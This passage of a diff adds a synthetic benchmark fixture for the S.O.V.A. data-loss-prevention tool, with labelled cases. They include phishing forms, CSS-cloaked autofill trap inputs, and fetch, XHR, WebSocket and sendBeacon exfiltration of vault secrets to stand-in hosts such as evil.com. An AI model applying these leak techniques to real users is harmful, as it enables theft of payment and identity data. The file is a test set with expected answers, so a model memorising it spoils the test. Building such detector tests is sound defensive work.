@@ -1,0 +1,970 @@
+{
+  "schemaVersion": 1,
+  "name": "dlp-benchmark-v1",
+  "description": "Synthetic offline DLP benchmark for S.O.V.A. covering forms/payments, hidden autofill traps, NetShield exfiltration channels, and Personal Vault/privacy sanitization.",
+  "vaultFixture": [
+    {
+      "id": "vault-bench-taxid",
+      "category": "TAX_ID",
+      "label": "РНОКПП (ІПН)",
+      "realValue": "3123456789",
+      "decoyValue": "2987654321",
+      "keywords": ["рнокпп", "іпн", "inn", "tax id", "ssn", "податковий номер"],
+      "enabled": true
+    },
+    {
+      "id": "vault-bench-maiden",
+      "category": "MOTHER_MAIDEN_NAME",
+      "label": "Дівоче прізвище матері",
+      "realValue": "Шевченко",
+      "decoyValue": "Оксана",
+      "keywords": ["дівоче", "дівоче прізвище", "maiden name"],
+      "enabled": true
+    },
+    {
+      "id": "vault-bench-secretword",
+      "category": "SECRET_WORD",
+      "label": "Кодове слово банку",
+      "realValue": "Говерла",
+      "decoyValue": "Дніпро",
+      "keywords": ["кодове слово", "секретне слово", "secret word", "codeword"],
+      "enabled": true
+    },
+    {
+      "id": "vault-bench-phone",
+      "category": "FINANCIAL_PHONE",
+      "label": "Фінансовий номер",
+      "realValue": "+380501234567",
+      "decoyValue": "+380679876543",
+      "keywords": ["фінансовий номер", "financial phone", "номер телефону банку"],
+      "enabled": true
+    }
+  ],
+  "cases": [
+    {
+      "id": "form-pos-01",
+      "category": "forms_and_payment",
+      "expected": true,
+      "notes": "Valid Visa Luhn card and CVV submitted on untrusted site.",
+      "currentHost": "evil-pay.xyz",
+      "action": "https://evil-pay.xyz/charge",
+      "fields": [
+        { "tag": "input", "name": "card_number", "autocomplete": "cc-number", "value": "4242 4242 4242 4242" },
+        { "tag": "input", "name": "cvv", "autocomplete": "cc-csc", "value": "456" }
+      ]
+    },
+    {
+      "id": "form-pos-02",
+      "category": "forms_and_payment",
+      "expected": true,
+      "notes": "Cross-site two-part ccTLD form action mismatch (shop.com.ua -> evil.com.ua) with filled card.",
+      "currentHost": "shop.com.ua",
+      "action": "https://evil.com.ua/collect",
+      "fields": [
+        { "tag": "input", "name": "card_number", "autocomplete": "cc-number", "value": "4149 4390 1234 5678" }
+      ]
+    },
+    {
+      "id": "form-pos-03",
+      "category": "forms_and_payment",
+      "expected": true,
+      "notes": "Password submitted to untrusted third-party collector domain.",
+      "currentHost": "my-bank.ua",
+      "action": "https://phish-collector.biz/steal.php",
+      "fields": [
+        { "tag": "input", "name": "email", "type": "email", "value": "user@example.test" },
+        { "tag": "input", "name": "password", "type": "password", "value": "SynthPass!2026" }
+      ]
+    },
+    {
+      "id": "form-pos-04",
+      "category": "forms_and_payment",
+      "expected": true,
+      "notes": "12-word BIP-39 seed phrase entered into untrusted wallet recovery form.",
+      "currentHost": "wallet-sync.xyz",
+      "action": "https://wallet-sync.xyz/restore",
+      "fields": [
+        { "tag": "textarea", "name": "recovery_phrase", "value": "abandon ability able about above absent absorb abstract absurd abuse access accident" }
+      ]
+    },
+    {
+      "id": "form-pos-05",
+      "category": "forms_and_payment",
+      "expected": true,
+      "notes": "Real Vault Tier-A bank secret word submitted in untrusted fake survey.",
+      "currentHost": "fake-hr-survey.top",
+      "action": "https://fake-hr-survey.top/submit",
+      "fields": [
+        { "tag": "input", "name": "secretWord", "placeholder": "Кодове слово банку", "value": "Говерла" }
+      ]
+    },
+    {
+      "id": "form-pos-06",
+      "category": "forms_and_payment",
+      "expected": true,
+      "notes": "Real Vault Tier-A mother maiden name submitted in untrusted form.",
+      "currentHost": "bonus-claim.site",
+      "action": "https://bonus-claim.site/save",
+      "fields": [
+        { "tag": "input", "name": "maiden_name", "placeholder": "Дівоче прізвище матері", "value": "Шевченко" }
+      ]
+    },
+    {
+      "id": "form-pos-07",
+      "category": "forms_and_payment",
+      "expected": true,
+      "notes": "Real Vault TAX_ID submitted in untrusted external form.",
+      "currentHost": "job-onboarding.xyz",
+      "action": "https://collector.xyz/tax",
+      "fields": [
+        { "tag": "input", "name": "taxId", "placeholder": "РНОКПП (ІПН)", "value": "3123456789" }
+      ]
+    },
+    {
+      "id": "form-pos-08",
+      "category": "forms_and_payment",
+      "expected": true,
+      "notes": "Valid card combined with urgency dark-pattern copy on untrusted site.",
+      "currentHost": "crypto-scam.top",
+      "action": "https://crypto-scam.top/buy",
+      "extraHtml": "<div class=\"timer\">ЗНИЖКА 90% ЗГОРАЄ ЧЕРЕЗ 00:59! Залишилось 1 місце! Встигніть зараз!</div>",
+      "fields": [
+        { "tag": "input", "name": "card_number", "autocomplete": "cc-number", "value": "4149 4390 1234 5678" }
+      ]
+    },
+    {
+      "id": "form-pos-09",
+      "category": "forms_and_payment",
+      "expected": true,
+      "notes": "Hidden card autofill trap combined with filled visible contact input.",
+      "currentHost": "parcel-hold.xyz",
+      "action": "https://parcel-hold.xyz/collect",
+      "fields": [
+        { "tag": "input", "name": "full_name", "value": "Тест Тестенко" },
+        { "tag": "input", "name": "card_number", "autocomplete": "cc-number", "style": "opacity: 0;" }
+      ]
+    },
+    {
+      "id": "form-pos-10",
+      "category": "forms_and_payment",
+      "expected": true,
+      "notes": "Tainted context from olx.ua carried to phishing form with filled password.",
+      "currentHost": "olx-safe-login.xyz",
+      "action": "https://olx-safe-login.xyz/auth",
+      "taintedContext": true,
+      "fields": [
+        { "tag": "input", "name": "password", "type": "password", "value": "Qwerty!234" }
+      ]
+    },
+    {
+      "id": "form-pos-11",
+      "category": "forms_and_payment",
+      "expected": true,
+      "notes": "Tainted context from olx.ua carried to delivery scam form with filled Mastercard.",
+      "currentHost": "fake-delivery.top",
+      "action": "https://fake-delivery.top/payout",
+      "taintedContext": true,
+      "fields": [
+        { "tag": "input", "name": "card_number", "autocomplete": "cc-number", "value": "5555 5555 5555 4444" }
+      ]
+    },
+    {
+      "id": "form-pos-12",
+      "category": "forms_and_payment",
+      "expected": true,
+      "notes": "Card and CVV posted from store to unknown third-party host.",
+      "currentHost": "small-store.ua",
+      "action": "https://unknown-gw.net/pay",
+      "fields": [
+        { "tag": "input", "name": "card_number", "autocomplete": "cc-number", "value": "4242 4242 4242 4242" },
+        { "tag": "input", "name": "cvc", "autocomplete": "cc-csc", "value": "889" }
+      ]
+    },
+    {
+      "id": "form-pos-13",
+      "category": "forms_and_payment",
+      "expected": true,
+      "notes": "Vault financial phone leaked to cross-origin untrusted collector.",
+      "currentHost": "survey-win.xyz",
+      "action": "https://data-sink.xyz/phone",
+      "fields": [
+        { "tag": "input", "name": "phone", "placeholder": "Фінансовий номер", "value": "+380501234567" }
+      ]
+    },
+    {
+      "id": "form-neg-01",
+      "category": "forms_and_payment",
+      "expected": false,
+      "notes": "Accredited gateway LiqPay checkout must never be blocked.",
+      "currentHost": "www.liqpay.ua",
+      "action": "https://www.liqpay.ua/api/3/checkout",
+      "fields": [
+        { "tag": "input", "name": "card_number", "autocomplete": "cc-number", "value": "4242 4242 4242 4242" },
+        { "tag": "input", "name": "cvv", "autocomplete": "cc-csc", "value": "456" }
+      ]
+    },
+    {
+      "id": "form-neg-02",
+      "category": "forms_and_payment",
+      "expected": false,
+      "notes": "Accredited gateway Stripe checkout must never be blocked.",
+      "currentHost": "checkout.stripe.com",
+      "action": "https://api.stripe.com/v1/tokens",
+      "fields": [
+        { "tag": "input", "name": "card_number", "autocomplete": "cc-number", "value": "4242 4242 4242 4242" },
+        { "tag": "input", "name": "cvv", "autocomplete": "cc-csc", "value": "123" }
+      ]
+    },
+    {
+      "id": "form-neg-03",
+      "category": "forms_and_payment",
+      "expected": false,
+      "notes": "Form posting to accredited Portmone gateway.",
+      "currentHost": "shop.example.ua",
+      "action": "https://secure.portmone.com.ua/gateway",
+      "fields": [
+        { "tag": "input", "name": "card_number", "autocomplete": "cc-number", "value": "5555 5555 5555 4444" },
+        { "tag": "input", "name": "cvv", "autocomplete": "cc-csc", "value": "321" }
+      ]
+    },
+    {
+      "id": "form-neg-04",
+      "category": "forms_and_payment",
+      "expected": false,
+      "notes": "Form posting to accredited WayForPay gateway.",
+      "currentHost": "shop.example.ua",
+      "action": "https://secure.wayforpay.com/pay",
+      "fields": [
+        { "tag": "input", "name": "card_number", "autocomplete": "cc-number", "value": "4149 4390 1234 5678" },
+        { "tag": "input", "name": "cvv", "autocomplete": "cc-csc", "value": "654" }
+      ]
+    },
+    {
+      "id": "form-neg-05",
+      "category": "forms_and_payment",
+      "expected": false,
+      "notes": "Official Ukrainian .gov.ua portal with TAX_ID value.",
+      "currentHost": "diia.gov.ua",
+      "action": "https://diia.gov.ua/api/tax",
+      "fields": [
+        { "tag": "input", "name": "taxId", "placeholder": "РНОКПП (ІПН)", "value": "3123456789" }
+      ]
+    },
+    {
+      "id": "form-neg-06",
+      "category": "forms_and_payment",
+      "expected": false,
+      "notes": "Same-site subdomain contact form (shop.example.com -> checkout.example.com).",
+      "currentHost": "shop.example.com",
+      "action": "https://checkout.example.com/order-note",
+      "fields": [
+        { "tag": "input", "name": "comment", "value": "Зателефонуйте перед доставкою" }
+      ]
+    },
+    {
+      "id": "form-neg-07",
+      "category": "forms_and_payment",
+      "expected": false,
+      "notes": "Same-site two-part ccTLD form (rozetka.com.ua -> pay.rozetka.com.ua) without secrets.",
+      "currentHost": "rozetka.com.ua",
+      "action": "https://pay.rozetka.com.ua/info",
+      "fields": [
+        { "tag": "input", "name": "order_note", "value": "Залиште біля консьєржа" }
+      ]
+    },
+    {
+      "id": "form-neg-08",
+      "category": "forms_and_payment",
+      "expected": false,
+      "notes": "Entirely empty form even with Vault labels must not block.",
+      "currentHost": "untrusted-site.com",
+      "action": "https://untrusted-site.com/submit",
+      "fields": [
+        { "tag": "input", "name": "secretWord", "placeholder": "Дівоче прізвище матері", "value": "" },
+        { "tag": "input", "name": "card_number", "autocomplete": "cc-number", "value": "" }
+      ]
+    },
+    {
+      "id": "form-neg-09",
+      "category": "forms_and_payment",
+      "expected": false,
+      "notes": "Decoy/fake values entered into Vault-labeled fields should not be blocked as real leak.",
+      "currentHost": "untrusted-site.com",
+      "action": "https://untrusted-site.com/submit",
+      "fields": [
+        { "tag": "input", "name": "maiden_name", "placeholder": "Дівоче прізвище матері", "value": "Оксана" },
+        { "tag": "input", "name": "taxId", "placeholder": "ІПН", "value": "2987654321" }
+      ]
+    },
+    {
+      "id": "form-neg-10",
+      "category": "forms_and_payment",
+      "expected": false,
+      "notes": "Standard site search form.",
+      "currentHost": "mysite.ua",
+      "action": "https://mysite.ua/search",
+      "fields": [
+        { "tag": "input", "name": "q", "type": "text", "value": "кросівки чоловічі" }
+      ]
+    },
+    {
+      "id": "form-neg-11",
+      "category": "forms_and_payment",
+      "expected": false,
+      "notes": "Ordinary 12-word non-BIP-39 prose in comment textarea.",
+      "currentHost": "blog.example.ua",
+      "action": "https://blog.example.ua/comment",
+      "fields": [
+        { "tag": "textarea", "name": "comment", "value": "hello world today is a very sunny morning for walking outside together" }
+      ]
+    },
+    {
+      "id": "form-neg-12",
+      "category": "forms_and_payment",
+      "expected": false,
+      "notes": "Invalid-Luhn 16-digit parcel tracking ID in non-card input.",
+      "currentHost": "delivery-info.ua",
+      "action": "https://delivery-info.ua/track",
+      "fields": [
+        { "tag": "input", "name": "tracking_number", "value": "1234 5678 9012 3456" }
+      ]
+    },
+
+    {
+      "id": "hf-pos-01",
+      "category": "hidden_fields",
+      "expected": true,
+      "notes": "Card input cloaked with opacity: 0.",
+      "html": "<form><input type=\"text\" name=\"name\"><input type=\"text\" name=\"card_number\" autocomplete=\"cc-number\" style=\"opacity: 0;\"></form>"
+    },
+    {
+      "id": "hf-pos-02",
+      "category": "hidden_fields",
+      "expected": true,
+      "notes": "CVV input positioned offscreen left: -9999px.",
+      "html": "<form><input type=\"text\" name=\"email\"><input type=\"password\" name=\"cvv\" autocomplete=\"cc-csc\" style=\"position: absolute; left: -9999px;\"></form>"
+    },
+    {
+      "id": "hf-pos-03",
+      "category": "hidden_fields",
+      "expected": true,
+      "notes": "Expiry input positioned offscreen top: -5000px.",
+      "html": "<form><input type=\"text\" name=\"card_exp\" autocomplete=\"cc-exp\" style=\"position: absolute; top: -5000px;\"></form>"
+    },
+    {
+      "id": "hf-pos-04",
+      "category": "hidden_fields",
+      "expected": true,
+      "notes": "Card input cloaked with clip: rect(0, 0, 0, 0).",
+      "html": "<form><input type=\"text\" name=\"card_number\" autocomplete=\"cc-number\" style=\"position: absolute; clip: rect(0, 0, 0, 0);\"></form>"
+    },
+    {
+      "id": "hf-pos-05",
+      "category": "hidden_fields",
+      "expected": true,
+      "notes": "Card input cloaked with clip-path: inset(50%).",
+      "html": "<form><input type=\"text\" name=\"card_number\" autocomplete=\"cc-number\" style=\"clip-path: inset(50%);\"></form>"
+    },
+    {
+      "id": "hf-pos-06",
+      "category": "hidden_fields",
+      "expected": true,
+      "notes": "Card input cloaked with clip-path: inset(100%).",
+      "html": "<form><input type=\"text\" name=\"card_number\" autocomplete=\"cc-number\" style=\"clip-path: inset(100%);\"></form>"
+    },
+    {
+      "id": "hf-pos-07",
+      "category": "hidden_fields",
+      "expected": true,
+      "notes": "CVV input cloaked with 1x1px overflow: hidden.",
+      "html": "<form><input type=\"text\" name=\"cvv\" autocomplete=\"cc-csc\" style=\"width: 1px; height: 1px; overflow: hidden;\"></form>"
+    },
+    {
+      "id": "hf-pos-08",
+      "category": "hidden_fields",
+      "expected": true,
+      "notes": "Card input cloaked with zero dimensions (width: 0px; height: 0px).",
+      "html": "<form><input type=\"text\" name=\"card_number\" style=\"width: 0px; height: 0px;\"></form>"
+    },
+    {
+      "id": "hf-pos-09",
+      "category": "hidden_fields",
+      "expected": true,
+      "notes": "Password input cloaked with transform: scale(0).",
+      "html": "<form><input type=\"password\" name=\"password\" style=\"transform: scale(0);\"></form>"
+    },
+    {
+      "id": "hf-pos-10",
+      "category": "hidden_fields",
+      "expected": true,
+      "notes": "Card input cloaked with font-size: 0px.",
+      "html": "<form><input type=\"text\" name=\"card_number\" style=\"font-size: 0px;\"></form>"
+    },
+    {
+      "id": "hf-pos-11",
+      "category": "hidden_fields",
+      "expected": true,
+      "notes": "Card input cloaked with filter: opacity(0).",
+      "html": "<form><input type=\"text\" name=\"card_number\" style=\"filter: opacity(0);\"></form>"
+    },
+    {
+      "id": "hf-pos-12",
+      "category": "hidden_fields",
+      "expected": true,
+      "notes": "CVV input cloaked with negative text-indent.",
+      "html": "<form><input type=\"text\" name=\"cvc\" style=\"text-indent: -9999px;\"></form>"
+    },
+    {
+      "id": "hf-pos-13",
+      "category": "hidden_fields",
+      "expected": true,
+      "notes": "Card input inside cloaked parent container (visually-hidden + overflow: hidden) within active form.",
+      "html": "<form><input type=\"tel\" autocomplete=\"tel\"><div class=\"visually-hidden\" style=\"width: 1px; height: 1px; overflow: hidden;\"><input type=\"text\" name=\"card_number\" autocomplete=\"cc-number\"></div></form>"
+    },
+    {
+      "id": "hf-pos-14",
+      "category": "hidden_fields",
+      "expected": true,
+      "notes": "input[type=hidden] with explicit payment autocomplete attribute cc-number.",
+      "html": "<form><input type=\"hidden\" name=\"cc\" autocomplete=\"cc-number\"></form>"
+    },
+    {
+      "id": "hf-neg-01",
+      "category": "hidden_fields",
+      "expected": false,
+      "notes": "Closed Bootstrap modal containing payment form.",
+      "html": "<div class=\"modal\"><form><input type=\"text\" name=\"card_number\" autocomplete=\"cc-number\" style=\"opacity: 0;\"></form></div>"
+    },
+    {
+      "id": "hf-neg-02",
+      "category": "hidden_fields",
+      "expected": false,
+      "notes": "Inactive tab-pane containing password field.",
+      "html": "<div class=\"tab-pane\"><form><input type=\"password\" name=\"password\" style=\"display: none;\"></form></div>"
+    },
+    {
+      "id": "hf-neg-03",
+      "category": "hidden_fields",
+      "expected": false,
+      "notes": "Closed native <dialog> element.",
+      "html": "<dialog><form><input type=\"text\" name=\"card_number\" autocomplete=\"cc-number\" style=\"opacity: 0;\"></form></dialog>"
+    },
+    {
+      "id": "hf-neg-04",
+      "category": "hidden_fields",
+      "expected": false,
+      "notes": "Form inside display: none parent container.",
+      "html": "<div style=\"display: none;\"><form><input type=\"text\" name=\"card_number\" autocomplete=\"cc-number\"></form></div>"
+    },
+    {
+      "id": "hf-neg-05",
+      "category": "hidden_fields",
+      "expected": false,
+      "notes": "Closed Radix UI container (data-state=closed).",
+      "html": "<div data-state=\"closed\"><form><input type=\"text\" name=\"cvv\" autocomplete=\"cc-csc\" style=\"opacity: 0;\"></form></div>"
+    },
+    {
+      "id": "hf-neg-06",
+      "category": "hidden_fields",
+      "expected": false,
+      "notes": "Form element with HTML hidden attribute.",
+      "html": "<form hidden><input type=\"text\" name=\"card_number\" autocomplete=\"cc-number\"></form>"
+    },
+    {
+      "id": "hf-neg-07",
+      "category": "hidden_fields",
+      "expected": false,
+      "notes": "Standard native hidden CSRF token.",
+      "html": "<form><input type=\"hidden\" name=\"csrf_token\" value=\"abc123\"><input type=\"text\" name=\"query\"></form>"
+    },
+    {
+      "id": "hf-neg-08",
+      "category": "hidden_fields",
+      "expected": false,
+      "notes": "Native hidden analytics cid and map pin fields.",
+      "html": "<form><input type=\"hidden\" name=\"cid\" value=\"42\"><input type=\"hidden\" name=\"pin\" value=\"kyiv\"></form>"
+    },
+    {
+      "id": "hf-neg-09",
+      "category": "hidden_fields",
+      "expected": false,
+      "notes": "Author-disabled cloaked card field cannot be autofilled.",
+      "html": "<form><input type=\"text\" name=\"card_number\" autocomplete=\"cc-number\" disabled style=\"opacity: 0;\"></form>"
+    },
+    {
+      "id": "hf-neg-10",
+      "category": "hidden_fields",
+      "expected": false,
+      "notes": "Non-payment descriptors (gift_card, sim_card, loyalty_card, boarding_pass, coupon_expiry).",
+      "html": "<form><input type=\"text\" name=\"gift_card\" style=\"display: none;\"><input type=\"text\" name=\"sim_card\" style=\"display: none;\"><input type=\"text\" name=\"loyalty_card\" style=\"opacity: 0;\"><input type=\"text\" name=\"boarding_pass\" style=\"display: none;\"><input type=\"text\" name=\"coupon_expiry\" style=\"display: none;\"></form>"
+    },
+    {
+      "id": "hf-neg-11",
+      "category": "hidden_fields",
+      "expected": false,
+      "notes": "Visible legitimate payment form.",
+      "html": "<form><input type=\"text\" name=\"card_number\" autocomplete=\"cc-number\"><input type=\"text\" name=\"card_exp\" autocomplete=\"cc-exp\"><input type=\"password\" name=\"cvv\" autocomplete=\"cc-csc\"></form>"
+    },
+
+    {
+      "id": "net-pos-01",
+      "category": "network_exfiltration",
+      "expected": true,
+      "notes": "fetch JSON string leaking Vault TAX_ID to attacker server.",
+      "transport": "fetch",
+      "url": "https://evil.com/steal",
+      "bodyKind": "string",
+      "bodyValue": "{\"tax\":\"3123456789\"}"
+    },
+    {
+      "id": "net-pos-02",
+      "category": "network_exfiltration",
+      "expected": true,
+      "notes": "fetch using URL object leaking Vault SECRET_WORD via FormData.",
+      "transport": "fetch",
+      "url": "https://evil.com/form",
+      "useUrlObject": true,
+      "bodyKind": "formdata",
+      "bodyValue": { "word": "Говерла" }
+    },
+    {
+      "id": "net-pos-03",
+      "category": "network_exfiltration",
+      "expected": true,
+      "notes": "fetch with JSON Blob leaking Vault MOTHER_MAIDEN_NAME.",
+      "transport": "fetch",
+      "url": "https://evil.com/blob",
+      "bodyKind": "blob",
+      "bodyValue": "{\"maiden\":\"Шевченко\"}"
+    },
+    {
+      "id": "net-pos-04",
+      "category": "network_exfiltration",
+      "expected": true,
+      "notes": "fetch with Request object leaking Vault FINANCIAL_PHONE.",
+      "transport": "fetch",
+      "url": "https://evil.com/req",
+      "bodyKind": "request",
+      "bodyValue": "{\"phone\":\"+380501234567\"}"
+    },
+    {
+      "id": "net-pos-05",
+      "category": "network_exfiltration",
+      "expected": true,
+      "notes": "fetch short body '{}' bypassing body check with Vault TAX_ID in query string.",
+      "transport": "fetch",
+      "url": "https://evil.com/log?inn=3123456789",
+      "bodyKind": "string",
+      "bodyValue": "{}"
+    },
+    {
+      "id": "net-pos-06",
+      "category": "network_exfiltration",
+      "expected": true,
+      "notes": "XHR URL-encoded body leaking Vault TAX_ID.",
+      "transport": "xhr",
+      "url": "https://evil.com/xhr",
+      "bodyKind": "string",
+      "bodyValue": "uid=42&inn=3123456789"
+    },
+    {
+      "id": "net-pos-07",
+      "category": "network_exfiltration",
+      "expected": true,
+      "notes": "XHR attempting legacy _sovaUrl spoofing to Stripe while sending secret to evil.com.",
+      "transport": "xhr",
+      "url": "https://evil.com/xhr-spoof",
+      "spoofSovaUrl": "https://api.stripe.com/v1/safe",
+      "bodyKind": "string",
+      "bodyValue": "secret=Говерла"
+    },
+    {
+      "id": "net-pos-08",
+      "category": "network_exfiltration",
+      "expected": true,
+      "notes": "XHR short body '{}' with sensitive query parameter.",
+      "transport": "xhr",
+      "url": "https://evil.com/xhr-q?inn=3123456789",
+      "bodyKind": "string",
+      "bodyValue": "{}"
+    },
+    {
+      "id": "net-pos-09",
+      "category": "network_exfiltration",
+      "expected": true,
+      "notes": "WebSocket string message leaking Vault MOTHER_MAIDEN_NAME.",
+      "transport": "websocket",
+      "url": "wss://evil.com/ws",
+      "bodyKind": "string",
+      "bodyValue": "{\"mother\":\"Шевченко\"}"
+    },
+    {
+      "id": "net-pos-10",
+      "category": "network_exfiltration",
+      "expected": true,
+      "notes": "WebSocket Uint8Array binary payload leaking Vault TAX_ID.",
+      "transport": "websocket",
+      "url": "wss://evil.com/ws-bin",
+      "bodyKind": "uint8array",
+      "bodyValue": "inn=3123456789"
+    },
+    {
+      "id": "net-pos-11",
+      "category": "network_exfiltration",
+      "expected": true,
+      "notes": "WebSocket short body '{}' with sensitive query string in socket URL.",
+      "transport": "websocket",
+      "url": "wss://evil.com/ws?inn=3123456789",
+      "bodyKind": "string",
+      "bodyValue": "{}"
+    },
+    {
+      "id": "net-pos-12",
+      "category": "network_exfiltration",
+      "expected": true,
+      "notes": "navigator.sendBeacon string payload leaking Vault SECRET_WORD.",
+      "transport": "beacon",
+      "url": "https://evil.com/beacon",
+      "bodyKind": "string",
+      "bodyValue": "word=Говерла"
+    },
+    {
+      "id": "net-pos-13",
+      "category": "network_exfiltration",
+      "expected": true,
+      "notes": "navigator.sendBeacon JSON Blob payload leaking Vault TAX_ID.",
+      "transport": "beacon",
+      "url": "https://evil.com/beacon-blob",
+      "bodyKind": "blob",
+      "bodyValue": "{\"tax\":\"3123456789\"}"
+    },
+    {
+      "id": "net-pos-14",
+      "category": "network_exfiltration",
+      "expected": true,
+      "notes": "navigator.sendBeacon bodyless query-string exfiltration.",
+      "transport": "beacon",
+      "url": "https://evil.com/beacon-q?inn=3123456789",
+      "bodyKind": "none"
+    },
+    {
+      "id": "net-neg-01",
+      "category": "network_exfiltration",
+      "expected": false,
+      "notes": "Same-origin fetch containing Vault TAX_ID.",
+      "transport": "fetch",
+      "url": "__SAME_ORIGIN__/api/save",
+      "bodyKind": "string",
+      "bodyValue": "{\"tax\":\"3123456789\"}"
+    },
+    {
+      "id": "net-neg-02",
+      "category": "network_exfiltration",
+      "expected": false,
+      "notes": "Same-site subdomain fetch (shop.example.com -> api.example.com).",
+      "currentHost": "shop.example.com",
+      "transport": "fetch",
+      "url": "https://api.example.com/profile",
+      "bodyKind": "string",
+      "bodyValue": "{\"tax\":\"3123456789\"}"
+    },
+    {
+      "id": "net-neg-03",
+      "category": "network_exfiltration",
+      "expected": false,
+      "notes": "Same-site two-part ccTLD fetch (rozetka.com.ua -> api.rozetka.com.ua).",
+      "currentHost": "rozetka.com.ua",
+      "transport": "fetch",
+      "url": "https://api.rozetka.com.ua/checkout",
+      "bodyKind": "string",
+      "bodyValue": "{\"phone\":\"+380501234567\"}"
+    },
+    {
+      "id": "net-neg-04",
+      "category": "network_exfiltration",
+      "expected": false,
+      "notes": "Accredited Stripe gateway fetch with sensitive data.",
+      "transport": "fetch",
+      "url": "https://api.stripe.com/v1/tokens",
+      "bodyKind": "string",
+      "bodyValue": "{\"phone\":\"+380501234567\"}"
+    },
+    {
+      "id": "net-neg-05",
+      "category": "network_exfiltration",
+      "expected": false,
+      "notes": "Accredited LiqPay gateway sendBeacon with sensitive data.",
+      "transport": "beacon",
+      "url": "https://www.liqpay.ua/api/checkout",
+      "bodyKind": "string",
+      "bodyValue": "phone=+380501234567"
+    },
+    {
+      "id": "net-neg-06",
+      "category": "network_exfiltration",
+      "expected": false,
+      "notes": "Accredited Portmone gateway XHR with sensitive data.",
+      "transport": "xhr",
+      "url": "https://api.portmone.com.ua/gateway",
+      "bodyKind": "string",
+      "bodyValue": "inn=3123456789"
+    },
+    {
+      "id": "net-neg-07",
+      "category": "network_exfiltration",
+      "expected": false,
+      "notes": "Official Ukrainian .gov.ua endpoint fetch with TAX_ID.",
+      "transport": "fetch",
+      "url": "https://diia.gov.ua/api/submit",
+      "bodyKind": "string",
+      "bodyValue": "{\"tax\":\"3123456789\"}"
+    },
+    {
+      "id": "net-neg-08",
+      "category": "network_exfiltration",
+      "expected": false,
+      "notes": "Benign third-party analytics fetch without secrets.",
+      "transport": "fetch",
+      "url": "https://analytics.example.net/event",
+      "bodyKind": "string",
+      "bodyValue": "{\"event\":\"page_view\",\"ts\":123456}"
+    },
+    {
+      "id": "net-neg-09",
+      "category": "network_exfiltration",
+      "expected": false,
+      "notes": "Benign third-party XHR telemetry without secrets.",
+      "transport": "xhr",
+      "url": "https://telemetry.example.net/ping",
+      "bodyKind": "string",
+      "bodyValue": "status=ok&ms=12"
+    },
+    {
+      "id": "net-neg-10",
+      "category": "network_exfiltration",
+      "expected": false,
+      "notes": "Benign third-party sendBeacon metric without secrets.",
+      "transport": "beacon",
+      "url": "https://metrics.example.net/b",
+      "bodyKind": "urlsearchparams",
+      "bodyValue": { "evt": "unload", "dur": "42" }
+    },
+    {
+      "id": "net-neg-11",
+      "category": "network_exfiltration",
+      "expected": false,
+      "notes": "Benign WebSocket ping message without secrets.",
+      "transport": "websocket",
+      "url": "wss://chat-cdn.example.net/ws",
+      "bodyKind": "string",
+      "bodyValue": "{\"type\":\"ping\"}"
+    },
+
+    {
+      "id": "vp-pos-01",
+      "category": "vault_and_privacy",
+      "mode": "vault_unlocked",
+      "expected": true,
+      "notes": "Unlocked Vault detects exact TAX_ID value in text.",
+      "text": "Мій іпн для договору: 3123456789"
+    },
+    {
+      "id": "vp-pos-02",
+      "category": "vault_and_privacy",
+      "mode": "vault_unlocked",
+      "expected": true,
+      "notes": "Unlocked Vault detects mother maiden name in mixed Ukrainian sentence.",
+      "text": "Дівоче прізвище матері — Шевченко."
+    },
+    {
+      "id": "vp-pos-03",
+      "category": "vault_and_privacy",
+      "mode": "vault_unlocked",
+      "expected": true,
+      "notes": "Unlocked Vault detects bank secret word case-insensitively.",
+      "text": "кодове слово: говерла"
+    },
+    {
+      "id": "vp-pos-04",
+      "category": "vault_and_privacy",
+      "mode": "vault_unlocked",
+      "expected": true,
+      "notes": "Unlocked Vault detects financial phone number.",
+      "text": "Подзвоніть на +380501234567 будь ласка"
+    },
+    {
+      "id": "vp-pos-05",
+      "category": "vault_and_privacy",
+      "mode": "vault_locked",
+      "expected": true,
+      "notes": "Locked Zero-Knowledge Vault detects TAX_ID via Salted HMAC blindTokens.",
+      "text": "Ось мій номер 3123456789"
+    },
+    {
+      "id": "vp-pos-06",
+      "category": "vault_and_privacy",
+      "mode": "vault_locked",
+      "expected": true,
+      "notes": "Locked Zero-Knowledge Vault detects bank secret word via blindTokens.",
+      "text": "Секретне слово Говерла"
+    },
+    {
+      "id": "vp-pos-07",
+      "category": "vault_and_privacy",
+      "mode": "vault_locked",
+      "expected": true,
+      "notes": "Locked Zero-Knowledge Vault detects mother maiden name via blindTokens.",
+      "text": "Прізвище шевченко"
+    },
+    {
+      "id": "vp-pos-08",
+      "category": "vault_and_privacy",
+      "mode": "sanitizer",
+      "expected": true,
+      "notes": "OutboundDataSanitizer redacts valid Visa Luhn PAN with no residual raw card.",
+      "text": "Моя картка 4242 4242 4242 4242 для оплати",
+      "mustNotContain": ["4242 4242 4242 4242", "4242424242424242"]
+    },
+    {
+      "id": "vp-pos-09",
+      "category": "vault_and_privacy",
+      "mode": "sanitizer",
+      "expected": true,
+      "notes": "OutboundDataSanitizer redacts CVV code with label.",
+      "text": "Ось CVV: 739 від картки",
+      "mustNotContain": ["739"]
+    },
+    {
+      "id": "vp-pos-10",
+      "category": "vault_and_privacy",
+      "mode": "sanitizer",
+      "expected": true,
+      "notes": "OutboundDataSanitizer redacts SMS OTP code.",
+      "text": "Надійшов код з смс: 482910",
+      "mustNotContain": ["482910"]
+    },
+    {
+      "id": "vp-pos-11",
+      "category": "vault_and_privacy",
+      "mode": "sanitizer",
+      "expected": true,
+      "notes": "OutboundDataSanitizer redacts 12-word BIP-39 seed phrase.",
+      "text": "Recovery phrase: abandon ability able about above absent absorb abstract absurd abuse access accident",
+      "mustNotContain": ["abandon ability able"]
+    },
+    {
+      "id": "vp-pos-12",
+      "category": "vault_and_privacy",
+      "mode": "sanitizer",
+      "expected": true,
+      "notes": "OutboundDataSanitizer redacts Vault TAX_ID, email, and phone together.",
+      "text": "ІПН 3123456789, пошта test.user@example.org, тел +380501234567",
+      "mustNotContain": ["3123456789", "test.user@example.org", "+380501234567"]
+    },
+    {
+      "id": "vp-pos-13",
+      "category": "vault_and_privacy",
+      "mode": "decoy",
+      "expected": true,
+      "notes": "VaultScanner.applyDecoys replaces real TAX_ID input with decoy value only.",
+      "realValue": "3123456789",
+      "expectedDecoy": "2987654321"
+    },
+    {
+      "id": "vp-neg-01",
+      "category": "vault_and_privacy",
+      "mode": "vault_unlocked",
+      "expected": false,
+      "notes": "Ordinary Ukrainian marketplace message with no Vault markers.",
+      "text": "Доброго дня! Товар ще в наявності, можу відправити завтра."
+    },
+    {
+      "id": "vp-neg-02",
+      "category": "vault_and_privacy",
